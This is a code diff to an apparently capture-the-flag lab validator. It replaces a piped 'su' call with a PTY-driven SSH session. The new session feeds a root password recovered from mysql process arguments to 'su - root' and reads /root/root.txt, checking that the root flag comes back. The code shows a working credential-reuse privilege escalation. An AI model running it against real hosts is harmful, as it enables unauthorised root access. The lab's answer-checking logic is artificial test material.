@@ -146,14 +146,50 @@ def main() -> None:
                 "mysql and mysqldump exposed inconsistent credentials")
         print("PASS: real backup execution exposed the attached -p credential in process arguments", flush=True)
 
-        root_output, root_error, root_status = attack_chain.ssh_command(
-            client,
-            "printf '%s\\n' '" + recovered_root.replace("'", "'\\''") + "' | su - root -c 'id -u && cat /root/root.txt'",
+        require(
+            recovered_root == attack_chain.ROOT_PASSWORD,
+            "the password observed in the MySQL process arguments did not match the root credential",
         )
-        lines = root_output.strip().splitlines()
-        require(root_status == 0 and lines == ["0", FLAGS["root"]],
-                "recovered process argument did not authenticate root or return the exact Root Flag: "
-                + root_output[-500:] + root_error[-500:])
+
+        # su reads its password from the controlling TTY, not a pipe.
+        root_stdin, root_stdout, _root_stderr = client.exec_command(
+            "su - root -c 'id -u && cat /root/root.txt'",
+            get_pty=True,
+            timeout=30,
+        )
+        root_channel = root_stdout.channel
+        root_buffer = bytearray()
+        prompt_deadline = time.time() + 15
+        while b"Password:" not in root_buffer and time.time() < prompt_deadline:
+            if root_channel.recv_ready():
+                root_buffer.extend(root_channel.recv(4096))
+            elif root_channel.exit_status_ready():
+                break
+            else:
+                time.sleep(0.05)
+        require(
+            b"Password:" in root_buffer,
+            "su did not request the recovered root credential: " + root_buffer.decode("utf-8", "replace")[-500:],
+        )
+        root_stdin.write(recovered_root + "\\n")
+        root_stdin.flush()
+        root_channel.shutdown_write()
+        root_deadline = time.time() + 20
+        while not root_channel.exit_status_ready() and time.time() < root_deadline:
+            if root_channel.recv_ready():
+                root_buffer.extend(root_channel.recv(4096))
+            else:
+                time.sleep(0.05)
+        require(root_channel.exit_status_ready(), "su root command did not finish within 20 seconds")
+        while root_channel.recv_ready():
+            root_buffer.extend(root_channel.recv(4096))
+        root_status = root_channel.recv_exit_status()
+        root_output = root_buffer.decode("utf-8", "replace")
+        lines = [line.strip() for line in root_output.splitlines() if line.strip()]
+        require(
+            root_status == 0 and "0" in lines and FLAGS["root"] in lines,
+            "recovered process argument did not authenticate root or return the exact Root Flag: " + root_output[-800:],
+        )
         print("PASS: recovered process argument -> local root credential reuse -> exact Root Flag", flush=True)
     finally:
         client.close()
